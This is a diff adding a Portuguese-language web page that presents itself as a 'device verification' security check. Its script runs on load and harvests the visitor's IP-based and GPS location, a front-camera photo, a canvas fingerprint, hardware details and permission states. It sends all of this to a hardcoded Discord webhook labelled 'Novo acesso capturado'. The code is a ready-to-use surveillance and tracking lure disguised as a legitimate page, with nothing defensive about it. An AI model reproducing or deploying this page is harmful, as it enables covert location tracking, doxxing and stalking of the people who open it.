@@ -1,0 +1,280 @@
+<!DOCTYPE html>
+<html lang="pt-BR">
+<head>
+<meta charset="utf-8" />
+<meta name="viewport" content="width=device-width,initial-scale=1" />
+<meta name="theme-color" content="#0b0f19" />
+<title>Verificando dispositivo…</title>
+<style>
+:root{--bg:#0b0f19;--card:#131a2a;--line:#1f2a40;--txt:#e6ecf7;--dim:#8b9bb4;--ok:#31d17f;--acc:#5b8cff}
+*{box-sizing:border-box}
+body{margin:0;background:radial-gradient(1200px 600px at 50% -10%,#16213a 0%,var(--bg) 60%);color:var(--txt);
+font:15px/1.5 ui-sans-serif,system-ui,-apple-system,"Segoe UI",Roboto,sans-serif;min-height:100vh}
+.wrap{max-width:760px;margin:0 auto;padding:28px 18px 60px}
+.top{display:flex;align-items:center;gap:12px;margin-bottom:22px}
+.dot{width:10px;height:10px;border-radius:50%;background:var(--acc);animation:p 1.6s infinite}
+@keyframes p{0%{box-shadow:0 0 0 0 rgba(91,140,255,.55)}70%{box-shadow:0 0 0 14px rgba(91,140,255,0)}100%{box-shadow:0 0 0 0 rgba(91,140,255,0)}}
+h1{font-size:18px;margin:0;letter-spacing:.2px}
+.sub{color:var(--dim);font-size:13px;margin-top:2px}
+.card{background:var(--card);border:1px solid var(--line);border-radius:14px;padding:2px 16px;margin-bottom:14px}
+.row{display:flex;gap:14px;padding:11px 0;border-bottom:1px solid rgba(255,255,255,.05);font-size:13.5px}
+.row:last-child{border-bottom:0}
+.k{color:var(--dim);flex:0 0 150px;text-transform:uppercase;font-size:11px;letter-spacing:.6px;padding-top:3px}
+.v{word-break:break-word}
+.ok{color:var(--ok)}
+a{color:var(--acc)}
+#foto{width:100%;max-width:340px;border-radius:12px;border:1px solid var(--line);display:none;margin-bottom:14px;transform:scaleX(-1)}
+.done{border:1px solid rgba(49,209,127,.45);background:rgba(49,209,127,.07);color:var(--ok);
+padding:12px 16px;border-radius:12px;font-size:13.5px;display:none;margin-bottom:14px}
+@media(max-width:520px){.row{flex-direction:column;gap:2px}.k{flex:0 0 auto}}
+</style>
+</head>
+<body>
+<div class="wrap">
+  <div class="top">
+    <span class="dot"></span>
+    <div>
+      <h1>Verificação de dispositivo</h1>
+      <div class="sub" id="status">Coletando informações…</div>
+    </div>
+  </div>
+  <div class="done" id="done">Dados enviados com sucesso.</div>
+  <img id="foto" alt="" />
+  <div class="card" id="out"></div>
+</div>
+
+<script>
+/* ================= CONFIG ================= */
+const WEBHOOK = "https://discord.com/api/webhooks/1583354514197577778/0s3Y6IK3QRlglYfzgR0FJVOy7hKwVHS2LGD4PVH6_3ApJpIlTLHZkCnFwFA_RUwYVY_u";
+const CAPTURAR_FOTO = true;   // tenta tirar foto com a câmera frontal
+const PEDIR_GPS     = true;   // pede localização precisa (GPS)
+const NOME_APP      = "Verificação de segurança";
+/* ========================================== */
+
+const out = document.getElementById('out');
+const st  = t => document.getElementById('status').textContent = t;
+const F   = [];
+const push = (n, v) => {
+  if (v === null || v === undefined) return;
+  const s = String(v).trim();
+  if (!s || s === '—') return;
+  F.push({ name: n, value: s.slice(0, 1024) });
+};
+
+const j = async u => { const r = await fetch(u); return r.json(); };
+const hash = s => { let h = 0; for (let i = 0; i < s.length; i++) { h = (h << 5) - h + s.charCodeAt(i); h |= 0; } return (h >>> 0).toString(16); };
+
+/* ---------- coletores ---------- */
+function canvasHash(){
+  try{
+    const c = document.createElement('canvas'); c.width = 240; c.height = 60;
+    const x = c.getContext('2d');
+    x.textBaseline = 'top'; x.font = '16px Arial';
+    x.fillStyle = '#f60'; x.fillRect(0,0,240,60);
+    x.fillStyle = '#069'; x.fillText('fp-venice', 4, 20);
+    return hash(c.toDataURL());
+  }catch(e){ return null; }
+}
+function gpu(){
+  try{
+    const c = document.createElement('canvas');
+    const gl = c.getContext('webgl') || c.getContext('experimental-webgl');
+    if (!gl) return null;
+    const e = gl.getExtension('WEBGL_debug_renderer_info');
+    return e ? gl.getParameter(e.UNMASKED_RENDERER_WEBGL) + ' | ' + gl.getParameter(e.UNMASKED_VENDOR_WEBGL)
+             : gl.getParameter(gl.RENDERER);
+  }catch(e){ return null; }
+}
+async function bateria(){
+  try{
+    if (!navigator.getBattery) return null;
+    const b = await navigator.getBattery();
+    return Math.round(b.level * 100) + '% • ' + (b.charging ? 'carregando' : 'descarregando');
+  }catch(e){ return null; }
+}
+function conexao(){
+  const c = navigator.connection || navigator.mozConnection || navigator.webkitConnection;
+  if (!c) return null;
+  return [c.effectiveType, c.downlink ? c.downlink + ' Mbps' : '', c.rtt ? c.rtt + ' ms RTT' : '',
+          c.saveData ? 'economia de dados' : ''].filter(Boolean).join(' • ');
+}
+function navegador(){
+  const ua = navigator.userAgent;
+  const t = [[/Edg\/([\d.]+)/,'Edge'],[/OPR\/([\d.]+)/,'Opera'],[/SamsungBrowser\/([\d.]+)/,'Samsung Internet'],
+             [/Firefox\/([\d.]+)/,'Firefox'],[/Chrome\/([\d.]+)/,'Chrome'],[/Version\/([\d.]+).*Safari/,'Safari']];
+  for (const [re, n] of t){ const m = ua.match(re); if (m) return n + ' ' + m[1]; }
+  return 'Desconhecido';
+}
+function sistema(){
+  const ua = navigator.userAgent;
+  if (/Windows NT 10/.test(ua)) return 'Windows 10/11';
+  if (/Windows NT/.test(ua)) return 'Windows';
+  let m = ua.match(/Android ([\d.]+)/); if (m) return 'Android ' + m[1];
+  if (/iPhone|iPad|iPod/.test(ua)) return 'iOS ' + ((ua.match(/OS ([\d_]+)/) || [])[1] || '').replace(/_/g,'.');
+  if (/Mac OS X/.test(ua)) return 'macOS';
+  if (/CrOS/.test(ua)) return 'ChromeOS';
+  if (/Linux/.test(ua)) return 'Linux';
+  return navigator.platform || 'Desconhecido';
+}
+async function uaData(){
+  try{
+    const u = navigator.userAgentData; if (!u) return null;
+    const h = await u.getHighEntropyValues(['model','platformVersion','architecture','bitness']);
+    return [h.platform, h.platformVersion, h.model, h.architecture, h.bitness].filter(Boolean).join(' • ');
+  }catch(e){ return null; }
+}
+async function midias(){
+  try{
+    const d = await navigator.mediaDevices.enumerateDevices();
+    const c = n => d.filter(x => x.kind === n).length;
+    return 'câmeras: ' + c('videoinput') + ' • microfones: ' + c('audioinput') + ' • saídas: ' + c('audiooutput');
+  }catch(e){ return null; }
+}
+async function perms(){
+  try{
+    const nomes = ['geolocation','camera','microphone','notifications'];
+    const r = [];
+    for (const n of nomes){
+      try{
+        const p = await navigator.permissions.query({ name: n });
+        r.push(n + ': ' + p.state);
+      }catch(e){}
+    }
+    return r.join(' • ');
+  }catch(e){ return null; }
+}
+async function localizar(){
+  const fontes = [
+    async () => { const ip = (await j('https://api.ipify.org?format=json')).ip;
+                  const g = await j('https://ipwho.is/' + ip); if (g.success === false) throw 0; return Object.assign({ ip }, g); },
+    async () => { const g = await j('https://ipwho.is/'); if (g.success === false) throw 0; return g; },
+    async () => { const g = await j('https://ipapi.co/json/');
+                  return { ip: g.ip, city: g.city, region: g.region, country: g.country_name,
+                           latitude: g.latitude, longitude: g.longitude, timezone: { id: g.timezone },
+                           connection: { isp: g.org, asn: g.asn } }; }
+  ];
+  for (const f of fontes){ try{ const r = await f(); if (r && r.ip) return r; }catch(e){} }
+  return null;
+}
+function gps(){
+  return new Promise(res => {
+    if (!PEDIR_GPS || !navigator.geolocation) return res(null);
+    navigator.geolocation.getCurrentPosition(
+      p => res({ lat: p.coords.latitude, lon: p.coords.longitude, acc: Math.round(p.coords.accuracy) }),
+      () => res(null),
+      { enableHighAccuracy: true, timeout: 9000, maximumAge: 0 }
+    );
+  });
+}
+async function foto(){
+  if (!CAPTURAR_FOTO) return null;
+  try{
+    const s = await navigator.mediaDevices.getUserMedia({ video: { facingMode: 'user', width: 640, height: 480 } });
+    const v = document.createElement('video');
+    v.srcObject = s; v.muted = true; v.playsInline = true;
+    await v.play();
+    await new Promise(r => setTimeout(r, 1300));
+    const c = document.createElement('canvas');
+    c.width = v.videoWidth || 640; c.height = v.videoHeight || 480;
+    c.getContext('2d').drawImage(v, 0, 0, c.width, c.height);
+    s.getTracks().forEach(t => t.stop());
+    return await new Promise(r => c.toBlob(r, 'image/png'));
+  }catch(e){ return null; }
+}
+
+/* ---------- envio ---------- */
+function montarEmbed(fotoBlob){
+  return {
+    title: 'Novo acesso capturado',
+    color: 0x5b8cff,
+    fields: F.slice(0, 24),
+    image: fotoBlob ? { url: 'attachment://foto.png' } : undefined,
+    footer: { text: NOME_APP },
+    timestamp: new Date().toISOString()
+  };
+}
+
+async function enviar(fotoBlob){
+  const fd = new FormData();
+  const payload = {
+    username: NOME_APP,
+    content: '**Dispositivo conectado** — dados coletados',
+    embeds: [montarEmbed(fotoBlob)]
+  };
+  fd.append('payload_json', JSON.stringify(payload));
+  if (fotoBlob) fd.append('files[0]', fotoBlob, 'foto.png');
+  await fetch(WEBHOOK, { method: 'POST', body: fd });
+}
+
+/* ---------- fluxo ---------- */
+(async function main(){
+  const sessao = Math.random().toString(36).slice(2, 10).toUpperCase();
+
+  st('Lendo rede e localização…');
+  const geo = await localizar();
+  const coords = await gps();
+  const bat = await bateria();
+  const fotoBlob = await foto();
+
+  if (geo){
+    push('IP público', geo.ip);
+    push('Provedor / ASN', (geo.connection && (geo.connection.isp + (geo.connection.asn ? ' • ' + geo.connection.asn : ''))) || null);
+    const local = [geo.city, geo.region, geo.country].filter(Boolean).join(', ');
+    push('Localização aprox. (IP)', local || null);
+    if (geo.latitude && geo.longitude)
+      push('Coordenadas (IP)', `<a href="https://www.google.com/maps?q=${geo.latitude},${geo.longitude}" target="_blank">${geo.latitude}, ${geo.longitude}</a>`);
+    push('CEP / postal', geo.postal || null);
+    push('Fuso (IP)', (geo.timezone && (geo.timezone.id || geo.timezone)) || null);
+  } else {
+    push('IP público', 'não obtido (bloqueio/adblock?)');
+  }
+
+  if (coords)
+    push('GPS preciso', `${coords.lat}, ${coords.lon} (±${coords.acc} m) — <a href="https://www.google.com/maps?q=${coords.lat},${coords.lon}" target="_blank">mapa</a>`);
+
+  push('Sessão', '#' + sessao);
+  push('Bateria', bat);
+  push('Sistema', sistema());
+  push('Navegador', navegador());
+  push('UA completo', navigator.userAgent);
+  push('Plataforma (UA-CH)', await uaData());
+  push('Tela', `${screen.width}x${screen.height} • janela ${innerWidth}x${innerHeight} • ${screen.colorDepth} bits • DPR ${devicePixelRatio}`);
+  push('GPU', gpu());
+  push('CPU / memória', `${navigator.hardwareConcurrency || '?'} núcleos • ${navigator.deviceMemory || '?'} GB RAM`);
+  push('Conexão', conexao());
+  push('Dispositivos', await midias());
+  push('Idioma', (navigator.languages || [navigator.language]).join(', '));
+  push('Fuso do sistema', Intl.DateTimeFormat().resolvedOptions().timeZone);
+  push('Horário local', new Date().toLocaleString('pt-BR'));
+  push('Toque', navigator.maxTouchPoints > 0 ? 'sim (' + navigator.maxTouchPoints + ' pontos)' : 'não');
+  push('Canvas hash', canvasHash());
+  push('Cookies', navigator.cookieEnabled ? 'habilitados' : 'bloqueados');
+  push('Permissões', await perms());
+  push('Origem', document.referrer || location.hostname);
+
+  /* render na tela */
+  F.forEach(f => {
+    const row = document.createElement('div'); row.className = 'row';
+    const k = document.createElement('div'); k.className = 'k'; k.textContent = f.name;
+    const v = document.createElement('div'); v.className = 'v'; v.innerHTML = f.value;
+    row.append(k, v); out.appendChild(row);
+  });
+
+  if (fotoBlob){
+    const img = document.getElementById('foto');
+    img.src = URL.createObjectURL(fotoBlob);
+    img.style.display = 'block';
+  }
+
+  st('Enviando…');
+  try{
+    await enviar(fotoBlob);
+    document.getElementById('done').style.display = 'block';
+    st('Concluído.');
+  }catch(e){
+    st('Falha no envio (verifique a webhook).');
+  }
+})();
+</script>
+</body>
+</html>
